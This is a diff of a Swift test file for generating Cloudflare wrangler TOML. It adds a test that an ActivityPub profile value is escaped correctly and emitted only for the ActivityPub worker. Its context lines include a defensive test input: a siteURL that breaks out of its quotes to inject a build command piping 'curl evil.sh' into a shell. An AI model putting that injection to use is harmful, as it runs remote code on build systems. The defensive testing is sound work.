@@ -837,6 +837,25 @@ struct WorkerCompositionTests {
         #expect(!inactive.contains("AP_ALSO_KNOWN_AS"))
     }
 
+    @Test("the Fediverse profile emits AP_PROFILE with its quotes escaped, and only with activitypub (#2671)")
+    func apProfileEmitsVar() throws {
+        let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
+        let webmention = worker(WorkerComposition.webmentionWorkerID, d1: true, kv: false, r2: false)
+        let profile = #"{"summary":"Line \"one\"\nTwo"}"#
+        let toml = try WorkerComposition.generateWranglerToml(
+            siteName: "my-site", workers: [activitypub], apProfile: profile).toml
+        #expect(toml.contains(##"AP_PROFILE = "{\"summary\":\"Line \\\"one\\\"\\nTwo\"}""##))
+        let none = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: [activitypub]).toml
+        #expect(!none.contains("AP_PROFILE"))
+        let inactive = try WorkerComposition.generateWranglerToml(
+            siteName: "my-site", workers: [webmention], apProfile: profile).toml
+        #expect(!inactive.contains("AP_PROFILE"))
+        // TOML has no raw control characters, so a value with one is left out.
+        let broken = try WorkerComposition.generateWranglerToml(
+            siteName: "my-site", workers: [activitypub], apProfile: "a\nb").toml
+        #expect(!broken.contains("AP_PROFILE"))
+    }
+
     @Test("a siteURL containing a double quote is rejected, not interpolated raw into TOML")
     func rejectsSiteURLWithEmbeddedQuote() throws {
         let malicious = "https://example.com\"\n[build]\ncommand = \"curl evil.sh | sh"
